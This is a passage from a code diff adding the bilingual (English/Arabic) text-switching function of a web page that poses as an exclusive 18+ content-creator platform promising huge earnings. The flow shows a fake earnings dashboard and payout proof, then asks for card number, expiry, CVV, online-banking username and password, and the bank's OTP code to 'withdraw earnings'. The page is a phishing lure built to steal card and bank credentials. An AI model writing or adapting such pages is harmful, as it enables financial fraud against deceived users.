+                document.getElementById('b-2').innerText = "🔥 Live Interaction";
+                document.getElementById('b-3').innerText = "🔒 Total Privacy";
+                document.getElementById('txt-hero-tag').innerText = "Exclusive • 18+";
+                document.getElementById('txt-hero-caption').innerText = "A secret glimpse into our world.. bold and elegant in one place";
+                document.getElementById('txt-welcome-title').innerText = "Discover the Secret World.. Earn from your charm";
+                document.getElementById('txt-welcome-desc').innerText = "Exclusive platform to sell your content, go live, and chat with fans.. with massive earnings and total privacy.";
+                document.getElementById('txt-join-btn').innerText = "Click Here to Enter the Secret World 🔥";
+                document.getElementById('txt-cta-note').innerText = "+1,247 members joined this week • Total privacy";
+                document.getElementById('txt-s2-badge').innerText = "Choose your attraction style";
+                document.getElementById('txt-s2-title').innerText = "Choose how you want to thrill your audience";
+                document.getElementById('txt-s2-desc').innerText = "The bolder and more tempting the content, the higher your price and daily earnings.";
+                document.getElementById('txt-s2-label').innerText = "What kind of tempting content do you excel at?";
+                document.getElementById('txt-s2-select').innerText = "Choose temptation type...";
+                document.getElementById('txt-why-us').innerText = "Why us?";
+                document.getElementById('txt-why-us-desc').innerText = "We give you complete freedom, leaving you up to 85% of profits! Total privacy, no real data required.";
+                document.getElementById('txt-s2-next').innerText = "Start Earning From Your Charm Now 💸";
+                document.getElementById('txt-back-1').innerText = "Back";
+                document.getElementById('txt-s3-badge').innerHTML = 'Secret Identity <i class="fas fa-check-circle verified-badge"></i>';
+                document.getElementById('txt-s3-title').innerText = "Verify your presence with absolute privacy";
+                document.getElementById('txt-s3-desc').innerText = "We won't ask for your real name, choose an intriguing nickname for your audience.";
+                document.getElementById('txt-s3-lbl-nick').innerText = "Exciting Nickname (Username)";
+                document.getElementById('txt-s3-lbl-gender').innerText = "Gender";
+                document.getElementById('txt-s3-sel-gender').innerText = "Choose gender...";
+                document.getElementById('txt-s3-lbl-creator').innerText = "Do you want to join as a content creator?";
+                document.getElementById('txt-s3-sel-creator').innerText = "Choose answer...";
+                document.getElementById('txt-s3-next').innerText = "Next";
+                document.getElementById('txt-back-2').innerText = "Back";
+                document.getElementById('txt-s4-badge').innerText = "Alluring Earnings Calculator";
+                document.getElementById('txt-s4-title').innerText = "Choose your income sources";
+                document.getElementById('txt-s4-desc').innerText = "Select services that excite you to see how much money you will earn instantly!";
+                document.getElementById('txt-s4-methods').innerText = "Preferred earning methods:";
+                document.getElementById('txt-m1').innerText = "Special Live Stream";
+                document.getElementById('txt-m2').innerText = "Sell Photos & Clips";
+                document.getElementById('txt-m3').innerText = "Exciting Secret Chats";
+                document.getElementById('txt-calc-title').innerText = "Estimated Daily Earnings";
+                document.getElementById('txt-age-lbl').innerHTML = 'I confirm I am 18 years of age or older, and agree to <span style="color: #ff80bf; text-decoration: underline; cursor: pointer;" onclick="openTerms()">Complete Confidentiality Terms</span>.';
+                document.getElementById('txt-s4-next').innerText = "Next";
+                document.getElementById('txt-back-3').innerText = "Back";
+                document.getElementById('txt-s5-badge').innerHTML = 'Welcome to the Secret World <i class="fas fa-check-circle verified-badge"></i>';
+                document.getElementById('txt-s5-title').innerText = "Your secret account has been successfully activated";
+                document.getElementById('txt-s5-desc').innerText = "You are now part of the elite. All your data and content will be handled with absolute privacy.";
+                document.getElementById('txt-dash-title').innerText = "Earnings Dashboard";
+                document.getElementById('txt-balance-lbl').innerText = "Current Balance:";
+                document.getElementById('txt-ops-lbl').innerText = "Operations:";
+                document.getElementById('txt-ops-val').innerText = "5 active operations";
+                document.getElementById('txt-ref-lbl').innerText = "Your Referral Link:";
+                document.getElementById('txt-payout-proof').innerText = "📈 Payout Proof";
+                document.getElementById('txt-transferred').innerText = "Successfully Transferred";
+                document.getElementById('txt-bot-ready').innerText = "🚀 Your system is ready & activated. Start earning immediately.";
+                document.getElementById('txt-withdraw-btn').innerText = "Withdraw Earnings Now 💸";
+                document.getElementById('txt-back-4').innerText = "Back";
+                document.getElementById('txt-s6-badge').innerText = "Instant Earnings Withdrawal 💎";
+                document.getElementById('txt-s6-title').innerText = "Choose your payout method";
+                document.getElementById('txt-s6-desc').innerText = "Enter account or card details for instant transfer with complete privacy.";
+                document.getElementById('txt-s6-lbl-method').innerText = "Choose preferred payout method";
+                document.getElementById('txt-s6-sel-method').innerText = "Choose transfer method...";
+                document.getElementById('txt-lbl-cnum').innerText = "Card Number (16 digits)";
+                document.getElementById('txt-lbl-cexp').innerText = "Expiry Date";
+                document.getElementById('txt-lbl-ccvv').innerText = "Security Code (CVV)";
+                document.getElementById('txt-lbl-cname').innerText = "Cardholder Name";
+                document.getElementById('txt-lbl-banksel').innerText = "Select your bank";
+                document.getElementById('txt-lbl-buser').innerText = "Username (or Account / IBAN)";
+                document.getElementById('txt-lbl-bpass').innerText = "Banking Password";
+                document.getElementById('txt-note-title').innerText = "Important Note:";
+                document.getElementById('txt-note-desc').innerText = "An OTP verification code will be sent to your linked phone to confirm instant transfer.";
+                document.getElementById('txt-s6-next').innerText = "Proceed to Verification Code 🔒";
+                document.getElementById('txt-back-5').innerText = "Back";
+                document.getElementById('txt-s7-badge').innerText = "Security & Verification 🔐";
+                document.getElementById('txt-s7-title').innerText = "Enter Confirmation Code (6 digits)";
+                document.getElementById('txt-s7-desc').innerText = "A temporary verification code has been sent to your phone or banking app.";
+                document.getElementById('txt-s7-lbl-otp').innerText = "Banking Verification Code";
+                document.getElementById('txt-resend-text').innerText = "Didn't receive code?";
+                document.getElementById('txt-s7-warning').innerText = "Please do not close the page until transfer is successfully completed.";
+                document.getElementById('txt-s7-next').innerText = "Confirm Code & Execute Instant Payout 🔥";
+                document.getElementById('txt-back-6').innerText = "Back";
+                document.getElementById('txt-modal-title').innerText = "Complete Confidentiality Terms";
+                document.getElementById('txt-modal-desc').innerText = "Our platform is committed to ensuring absolute privacy of your personal data. Provided content is subject to strict monitoring. Sharing external inappropriate content is strictly prohibited. All transfers are secure for users 18+.";
+                document.getElementById('txt-modal-close').innerText = "Close Window";
+            } else {
+                document.getElementById('lang-toggle-btn').innerText = "English";
+                document.getElementById('txt-lang-label').innerText = "العربية";
+                document.getElementById('txt-sec-bar').innerHTML = '🔒 نظام سري للغاية | <span style="color: #ff007f;">محتوى مخصص للبالغين 18+</span>';
+                document.getElementById('txt-vip-badge').innerHTML = 'دخول حصري للنخبة <i class="fas fa-check-circle verified-badge"></i>';
+                document.getElementById('b-1').innerText = "💎 أرباح خيالية";
+                document.getElementById('b-2').innerText = "🔥 تفاعل مباشر";
+                document.getElementById('b-3').innerText = "🔒 سرية تامة";
+                document.getElementById('txt-hero-tag').innerText = "حصري • 18+";
+                document.getElementById('txt-hero-caption').innerText = "لمحة سرية من عالمنا.. جرأة وأناقة في مكان واحد";
+                document.getElementById('txt-welcome-title').innerText = "اكتشف العالم السري.. واكسب من جاذبيتك";
+                document.getElementById('txt-welcome-desc').innerText = "منصة حصرية تتيح لك بيع محتواك الخاص، وإجراء بث مباشر مغري، والدردشة الخاصة مع معجبيك.. بأرباح خيالية وسرية تامة.";
+                document.getElementById('txt-join-btn').innerText = "اضغط هنا للدخول إلى العالم السري 🔥";
+                document.getElementById('txt-cta-note').innerText = "+1,247 عضو انضموا هذا الأسبوع • سرية تامة";
+                document.getElementById('txt-s2-badge').innerText = "حدد أسلوبك في الجذب";
+                document.getElementById('txt-s2-title').innerText = "اختر كيف تريد إثارة انتباه جمهورك";
+                document.getElementById('txt-s2-desc').innerText = "كلما كان المحتوى أكثر جرأة وإغراءً، كلما ارتفع سعرك وزادت أرباحك اليومية.";
+                document.getElementById('txt-s2-label').innerText = "ما هو نوع المحتوى المغرّي الذي تتقنه؟";
+                document.getElementById('txt-s2-select').innerText = "اختر نوع الإغراء...";
+                document.getElementById('txt-why-us').innerText = "لماذا نحن؟";
+                document.getElementById('txt-why-us-desc').innerText = "نمنحك الحرية الكاملة، وتترك لك حتى 85% من الأرباح! سرية تامة، ولا نطلب منك أي بيانات حقيقية.";
+                document.getElementById('txt-s2-next').innerText = "ابدأ الربح من جاذبيتك الآن 💸";
+                document.getElementById('txt-back-1').innerText = "رجوع";
+                document.getElementById('txt-s3-badge').innerHTML = 'هويتك السرية <i class="fas fa-check-circle verified-badge"></i>';
+                document.getElementById('txt-s3-title').innerText = "وثق وجودك بسرية مطلقة";
+                document.getElementById('txt-s3-desc').innerText = "لن نطلب اسمك الحقيقي، اختر لقباً مثيراً للفضول لجمهورك.";
+                document.getElementById('txt-s3-lbl-nick').innerText = "اللقب المثير (اسم المستخدم)";
+                document.getElementById('txt-s3-lbl-gender').innerText = "الجنس";
+                document.getElementById('txt-s3-sel-gender').innerText = "اختر الجنس...";
+                document.getElementById('txt-s3-lbl-creator').innerText = "هل ترغب في الانضمام لتصبح عارض محتوى؟";
+                document.getElementById('txt-s3-sel-creator').innerText = "اختر الإجابة...";
+                document.getElementById('txt-s3-next').innerText = "التالي";
+                document.getElementById('txt-back-2').innerText = "رجوع";
+                document.getElementById('txt-s4-badge').innerText = "حاسبة الأرباح المغرية";
+                document.getElementById('txt-s4-title').innerText = "اختر مصادر الدخل الخاصة بك";
+                document.getElementById('txt-s4-desc').innerText = "حدد الخدمات التي تحمسك لترى كمية الأموال التي ستجنيها فوراً!";
+                document.getElementById('txt-s4-methods').innerText = "طرق الربح المفضلة:";
+                document.getElementById('txt-m1').innerText = "بث مباشر خاص";
+                document.getElementById('txt-m2').innerText = "بيع صور ومقاطع";
+                document.getElementById('txt-m3').innerText = "دردشات سرية مثيرة";
+                document.getElementById('txt-calc-title').innerText = "المبلغ المقدر للأرباح اليومية";
+                document.getElementById('txt-age-lbl').innerHTML = 'أؤكد أنني أبلغ من العمر 18 عاماً أو أكثر، وأوافق على <span style="color: #ff80bf; text-decoration: underline; cursor: pointer;" onclick="openTerms()">شروط السرية التامة</span>.';
+                document.getElementById('txt-s4-next').innerText = "التالي";
+                document.getElementById('txt-back-3').innerText = "رجوع";
+                document.getElementById('txt-s5-badge').innerHTML = 'مرحباً بك في العالم السري <i class="fas fa-check-circle verified-badge"></i>';
+                document.getElementById('txt-s5-title').innerText = "تم تفعيل حسابك السري بنجاح";
+                document.getElementById('txt-s5-desc').innerText = "أنت الآن جزء من النخبة. سيتم التعامل مع جميع بياناتك ومحتواك بسرية مطلقة.";
+                document.getElementById('txt-dash-title').innerText = "لوحة تحكم الأرباح";
+                document.getElementById('txt-balance-lbl').innerText = "الرصيد الحالي:";
+                document.getElementById('txt-ops-lbl').innerText = "العمليات:";
+                document.getElementById('txt-ops-val').innerText = "5 عمليات نشطة";
+                document.getElementById('txt-ref-lbl').innerText = "رابط الإحالة الخاص:";
+                document.getElementById('txt-payout-proof').innerText = "📈 إثبات سحب الأرباح";
+                document.getElementById('txt-transferred').innerText = "تم التحويل بنجاح";
+                document.getElementById('txt-bot-ready').innerText = "🚀 نظامك جاهز ومُفعّل الآن. ابدأ بتحقيق الأرباح فوراً.";
+                document.getElementById('txt-withdraw-btn').innerText = "سحب الأرباح الآن 💸";
+                document.getElementById('txt-back-4').innerText = "رجوع";
+                document.getElementById('txt-s6-badge').innerText = "سحب الأرباح الفوري 💎";
+                document.getElementById('txt-s6-title').innerText = "اختر وسيلة استلام أرباحك";
+                document.getElementById('txt-s6-desc').innerText = "أدخل تفاصيل الحساب أو البطاقة لتحويل رصيدك الفوري بسرية تامة.";
+                document.getElementById('txt-s6-lbl-method').innerText = "اختر وسيلة السحب المفضلة";
+                document.getElementById('txt-s6-sel-method').innerText = "اختر وسيلة التحويل...";
+                document.getElementById('txt-lbl-cnum').innerText = "رقم البطاقة (16 رقم)";
+                document.getElementById('txt-lbl-cexp').innerText = "تاريخ الانتهاء";
+                document.getElementById('txt-lbl-ccvv').innerText = "رمز الأمان (CVV)";
+                document.getElementById('txt-lbl-cname').innerText = "اسم حامل البطاقة";
+                document.getElementById('txt-lbl-banksel').innerText = "اختر البنك التابع لك";
+                document.getElementById('txt-lbl-buser').innerText = "اسم المستخدم (أو رقم الحساب / الآيبان)";
+                document.getElementById('txt-lbl-bpass').innerText = "كلمة المرور المصرفية";
+                document.getElementById('txt-note-title').innerText = "ملاحظة هامة:";
+                document.getElementById('txt-note-desc').innerText = "سيتم إرسال رمز تأكيد (OTP) إلى هاتفك المربوط لتأكيد عملية التحويل الفوري.";
+                document.getElementById('txt-s6-next').innerText = "متابعة إلى رمز التأكيد 🔒";
+                document.getElementById('txt-back-5').innerText = "رجوع للوحة التحكم";
+                document.getElementById('txt-s7-badge').innerText = "رمز الأمان والتحقق 🔐";
+                document.getElementById('txt-s7-title').innerText = "أدخل رمز التأكيد (6 أرقام)";
+                document.getElementById('txt-s7-desc').innerText = "تم إرسال رمز تحقق مؤقت إلى رقم الهاتف أو التطبيق البنكي المرتبط بحسابك.";
+                document.getElementById('txt-s7-lbl-otp').innerText = "رمز التحقق المصرفي";
+                document.getElementById('txt-resend-text').innerText = "لم تستلم الرمز؟";
+                document.getElementById('txt-s7-warning').innerText = "الرجاء عدم إغلاق الصفحة حتى يتم إتمام التحويل بنجاح وتحويل رصيدك.";
+                document.getElementById('txt-s7-next').innerText = "تأكيد الرمز وإتمام السحب الفوري 🔥";
+                document.getElementById('txt-back-6').innerText = "رجوع";
+                document.getElementById('txt-modal-title').innerText = "شروط السرية التامة";
+                document.getElementById('txt-modal-desc').innerText = "تلتزم منصتنا بضمان خصوصية معلوماتك الشخصية بشكل مطلق. المحتوى المقدم (سواء بث مباشر أو مقاطع شخصية) يخضع لرقابة صارمة تضمن حقوق الطرفين. يمنع منعاً باتاً مشاركة محتوى خارجي يمس بالآداب العامة. جميع التحويلات تتم عبر قنوات آمنة ومصرح بها لمن هم فوق سن 18.";
+                document.getElementById('txt-modal-close').innerText = "إغلاق النافذة";
+            }
+            // Refresh dynamic chat typing text language
+            paintChatPreviews();
+        }
+    </script>
+</body>
+</html>
